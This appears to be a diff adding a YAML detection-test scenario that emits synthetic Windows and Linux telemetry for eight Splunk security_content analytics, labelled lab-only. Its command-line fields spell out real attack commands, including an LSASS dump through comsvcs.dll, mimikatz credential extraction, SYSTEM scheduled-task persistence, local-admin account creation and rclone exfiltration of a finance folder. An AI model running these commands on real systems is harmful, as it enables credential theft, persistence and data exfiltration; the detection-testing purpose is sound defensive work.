@@ -1,0 +1,118 @@
+# Detection-aligned scenario ported from splunk/security_content (Apache-2.0,
+# Copyright Splunk Inc.). Each stage's steps are hand-crafted to trip one real
+# detections/**/*.yml analytic from that repo: the process/service field values
+# below are chosen to match the detection's `search` (SPL) filter conditions,
+# not copied SPL. `note:` names the detection; `mitre:` is its `mitre_attack_id`.
+# See THIRD-PARTY-NOTICES.md and licenses/security_content-Apache-2.0.txt.
+# dev/lab-only: renders the telemetry a detection alerts ON; it does not run
+# any real attack tooling.
+name: security-content
+description: >
+  Eight stages, each engineered to trip one splunk/security_content detection:
+  LSASS dumped via comsvcs.dll, mimikatz.exe execution, whoami discovery, a
+  schtasks SYSTEM persistence task, a net.exe local-admin account, a Linux
+  useradd, a service installed outside standard system paths, and an rclone
+  exfil command line. Every stage carries the detection's ATT&CK id.
+modality: events
+
+stages:
+  - id: 1
+    name: credential_access
+    mitre: [T1003.001]
+    note: "Dump LSASS via comsvcs DLL — rundll32 comsvcs.dll MiniDump"
+    gap_after: 10
+    steps:
+      - do: win_proc_create
+        host: WS-SC-01
+        user: sc.tester
+        proc: 'C:\Windows\System32\rundll32.exe'
+        parent: 'C:\Windows\System32\cmd.exe'
+        cmdline: 'rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 4821 C:\Windows\Temp\lsass_dc.dmp full'
+
+  - id: 2
+    name: mimikatz
+    mitre: [T1003]
+    note: "Windows Mimikatz Binary Execution — process_name=mimikatz.exe"
+    gap_after: 10
+    steps:
+      - do: win_proc_create
+        host: WS-SC-01
+        user: sc.tester
+        proc: 'C:\Users\Public\mimikatz.exe'
+        parent: 'C:\Windows\System32\cmd.exe'
+        cmdline: 'mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" exit'
+
+  - id: 3
+    name: discovery
+    mitre: [T1033]
+    note: "System User Discovery With Whoami — process_name=whoami.exe"
+    gap_after: 5
+    steps:
+      - do: win_proc_create
+        host: WS-SC-01
+        user: sc.tester
+        proc: 'C:\Windows\System32\whoami.exe'
+        parent: 'C:\Windows\System32\cmd.exe'
+        cmdline: 'whoami.exe /all'
+
+  - id: 4
+    name: persistence_schtasks
+    mitre: [T1053.005]
+    note: "Windows Schtasks Create Run As System — /create ... /ru ... system"
+    gap_after: 10
+    steps:
+      - do: win_proc_create
+        host: WS-SC-01
+        user: sc.tester
+        proc: 'C:\Windows\System32\schtasks.exe'
+        parent: 'C:\Windows\System32\cmd.exe'
+        cmdline: 'schtasks.exe /create /tn "WinUpdateCheck" /tr "C:\Windows\Temp\svc.exe" /sc onstart /ru system /f'
+
+  - id: 5
+    name: account_creation
+    mitre: [T1136.001]
+    note: "Windows Create Local Administrator Account Via Net — net.exe .../add .../administrators"
+    gap_after: 10
+    steps:
+      - do: win_proc_create
+        host: WS-SC-01
+        user: sc.tester
+        proc: 'C:\Windows\System32\net.exe'
+        parent: 'C:\Windows\System32\cmd.exe'
+        cmdline: 'net.exe localgroup administrators svc_helpdesk /add'
+
+  - id: 6
+    name: linux_account_creation
+    mitre: [T1136.001]
+    note: "Linux Add User Account — process_name IN (useradd, adduser)"
+    gap_after: 10
+    steps:
+      - do: linux_log
+        host: srv-sc01
+        pri: 86
+        prog: "useradd[5210]"
+        msg: "new user: name=svc_relay, UID=1003, GID=1003, home=/home/svc_relay, shell=/bin/bash"
+
+  - id: 7
+    name: suspicious_service
+    mitre: [T1569.002]
+    note: "Windows Service Created With Suspicious Service Path — ImagePath outside \\Windows\\, Program Files, ProgramData, %systemroot%"
+    gap_after: 10
+    steps:
+      - do: win_service_install
+        host: WS-SC-01
+        svc: WinPerfMon
+        path: 'C:\PerfLogs\svchost_upd.exe'
+
+  - id: 8
+    name: exfiltration
+    mitre: [T1020]
+    note: "Detect RClone Command-Line Usage — rclone.exe ... --config/--transfers/--no-check-certificate"
+    gap_after: 0
+    steps:
+      - do: win_proc_create
+        host: WS-SC-01
+        user: sc.tester
+        proc: 'C:\Users\sc.tester\AppData\Local\rclone\rclone.exe'
+        parent: 'C:\Windows\System32\cmd.exe'
+        cmdline: 'rclone.exe copy D:\Finance\2026 remote:backup --config C:\Users\sc.tester\.config\rclone\rclone.conf --transfers 8 --no-check-certificate'
